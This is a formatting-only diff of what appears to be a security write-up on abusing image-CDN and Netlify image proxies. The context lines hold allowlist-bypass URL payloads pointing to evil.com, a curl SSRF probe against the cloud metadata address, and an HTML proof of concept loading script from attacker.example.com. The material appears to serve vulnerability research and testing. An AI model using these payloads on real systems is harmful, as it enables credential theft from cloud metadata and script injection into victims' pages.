@@ -33,6 +33,7 @@ Content-Type: application/javascript
 ```
 
 **Generic CDN URL patterns:**
+
 ```
 https://cdn.target.example.com/images?src=ATTACKER_URL
 https://images.target.example.com/?url=ATTACKER_URL
@@ -42,7 +43,7 @@ https://resize.target.example.com/fetch/ATTACKER_URL
 ## Variant 2: URL Parser Confusion for Domain Allowlist Bypass
 
 | Payload | Validator sees | Fetcher connects to |
-|---|---|---|
+| --- | --- | --- |
 | `https://allowed.example.com@evil.com/` | `allowed.example.com` (userinfo trick) | `evil.com` |
 | `https://allowed.example.com.evil.com/` | may pass suffix match | attacker host |
 | `https://allowed.example.com%2F@evil.com/` | percent-encoded slash confusion | `evil.com` |
@@ -60,6 +61,7 @@ Host: target.example.com
 ```
 
 **SSRF probe:**
+
 ```bash
 curl "https://target.example.com/.netlify/images?url=http://169.254.169.254/latest/meta-data/"
 ```
@@ -94,6 +96,7 @@ curl -v "$PROXY_URL"
 ```
 
 **POC:**
+
 ```html
 <script src="https://target.example.com/.netlify/images?url=https://attacker.example.com/payload.js"></script>
 ```
